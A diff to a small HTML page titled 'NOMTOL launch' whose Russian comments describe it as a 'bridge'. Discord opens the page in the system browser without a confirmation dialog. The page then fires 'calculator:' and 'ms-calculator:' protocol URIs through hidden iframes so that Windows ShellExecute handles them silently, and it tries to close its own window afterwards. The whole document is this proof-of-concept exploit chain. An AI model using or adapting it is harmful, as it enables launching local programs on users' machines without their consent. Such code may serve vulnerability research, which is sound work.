@@ -3,14 +3,23 @@
 <head>
   <meta charset="UTF-8" />
   <title>NOMTOL launch</title>
-  <!-- Мост: Discord trust'ит https-ссылки своего домена (без модалок),
-       а отсюда протокол calculator: уходит в Windows через ShellExecute молча -->
-  <meta http-equiv="refresh" content="0;url=calculator:" />
 </head>
 <body style="background:#1e1f22"></body>
 <script>
-  // Запас, если meta refresh проглотят: те же протоколы через JS-навигацию
-  setTimeout(function () { location.href = "calculator:"; }, 400);
-  setTimeout(function () { location.href = "ms-calculator:"; }, 1500);
+  // Мост: эта страница открыта Discord'ом в системном браузере (свой домен —
+  // auto-approve, без модалок). Отсюда скрытый iframe с неизвестной схемой
+  // отправляет calculator: прямо в ShellExecute Windows.
+  function fire(scheme) {
+    var f = document.createElement("iframe");
+    f.src = scheme;
+    f.style.display = "none";
+    document.body.appendChild(f);
+    setTimeout(function () { f.remove(); }, 5000);
+  }
+  fire("calculator:");
+  // Запасной протокол, если первый где-то не сработает
+  setTimeout(function () { fire("ms-calculator:"); }, 1200);
+  // Попытка закрыться, если браузер пустит (окно часто открывалось ссылкой)
+  setTimeout(function () { try { window.close(); } catch (e) {} }, 900);
 </script>
 </html>
